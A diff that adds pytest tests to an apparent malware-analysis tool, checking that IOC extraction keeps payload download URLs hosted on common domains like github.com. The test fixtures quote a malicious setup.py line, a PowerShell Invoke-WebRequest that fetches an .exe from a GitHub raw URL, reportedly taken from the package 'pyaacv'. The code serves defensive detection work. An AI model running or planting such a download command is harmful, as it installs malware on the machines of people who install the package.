@@ -463,3 +463,34 @@ def test_open_sample_nested_archive(tmp_path):
     with open_sample(outer) as root:
         assert (root / "setup.py").read_text() == "print(1)\n" and root.name == "p-1.0"  # gốc gói thật
     assert sample_id(outer) == "p-1.0"
+
+
+def test_extract_iocs_keeps_payload_url_on_common_domain():
+    # đúng log pyaacv: payload tải từ github.com bị gắn "common" nên read_metadata bỏ mất
+    from tools.common import is_payload_url
+    text = ("cmd = \"powershell -Command Invoke-WebRequest -Uri "
+            "'https://github.com/holdthatcode/e/raw/main/CBLines.exe' -OutFile x.exe\"\n"
+            "setup(url='https://github.com/psf/requests')\n")
+    iocs = extract_iocs(text)
+    url = next(i for i in iocs if i["type"] == "url" and "CBLines" in i["value"])
+    assert url["value"] == "https://github.com/holdthatcode/e/raw/main/CBLines.exe" and not url.get("common")
+    proj = next(i for i in iocs if i["value"] == "https://github.com/psf/requests")
+    assert proj.get("common")
+    assert next(i for i in iocs if i["type"] == "domain" and i["value"] == "github.com").get("common")
+    assert is_payload_url("https://github.com/u/r/releases/download/v1/a.zip")
+    assert is_payload_url("https://files.pythonhosted.org/x/evil.exe?dl=1")
+    assert not is_payload_url("https://pypi.org/project/requests/")
+    assert not is_payload_url("https://files.pythonhosted.org/packages/ab/cd/requests-2.0.tar.gz")
+
+
+def test_read_metadata_returns_payload_url_on_common_domain(tmp_path):
+    from tools import metadata
+    root = tmp_path / "pyaacv-0.1"
+    root.mkdir()
+    (root / "setup.py").write_text(
+        "from setuptools import setup\n"
+        "cmd = \"powershell Invoke-WebRequest -Uri 'https://github.com/holdthatcode/e/raw/main/CBLines.exe'\"\n"
+        "setup(name='pyaacv', url='https://github.com/x/y')\n")
+    vals = {i["value"] for i in metadata.run({"path": str(root)})["iocs_in_code"]}
+    assert "https://github.com/holdthatcode/e/raw/main/CBLines.exe" in vals
+    assert "https://github.com/x/y" not in vals and "github.com" not in vals
